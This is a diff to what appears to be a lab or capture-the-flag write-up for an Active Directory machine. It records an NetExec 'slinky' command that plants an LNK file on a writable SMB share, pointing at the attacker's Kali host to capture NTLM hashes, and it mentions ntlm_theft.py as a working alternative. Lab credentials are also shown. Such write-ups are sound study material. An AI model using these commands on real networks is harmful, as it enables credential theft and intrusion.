@@ -103,6 +103,8 @@ DOMAIN=BUILDINGMAGIC.LOCAL
 IP=10.1.219.178
 USER=h.potch
 PASS=NewPass123!
+KALI=10.200.148.210
+SHARE=File-Share
 ## Initial Access 
 
 ### I did'nt find any  attack **vector** for now , And I looked back for the smb share files. And I found there was an writable share.
@@ -141,7 +143,7 @@ SMBMap - Samba Share Enumerator v1.10.7 | Shawn Evans - ShawnDEvans@gmail.com
 ### Writing a link to SMB share
 
 ```
-nxc smb $IP -u "$USER" -p "$PASS" -d $DOMAIN -M slinky -o SERVER=$ATTACKER NAME=@Q4_report
+nxc smb $IP -u "$USER" -p "$PASS" -d $DOMAIN -M slinky -o SERVER=$KALI NAME=@Q4_report
 
 /usr/lib/python3/dist-packages/lsassy/impacketfile.py:90: SyntaxWarning: 'return' in a 'finally' block
   return True
@@ -163,7 +165,9 @@ SLINKY      10.1.219.178    445    DC01             [+] Created LNK file on the 
 ```
 
 
-**Sidenote:** I stuck here, because the responder never respond
+**Sidenote:** I stuck here, because the responder never respond. After a few time, I tried again . The slinky doesn't work for me. But the ntlm_theft.py does work
+
+###
 
 ## Privilege Escalation 
 ## Post Exploitation 
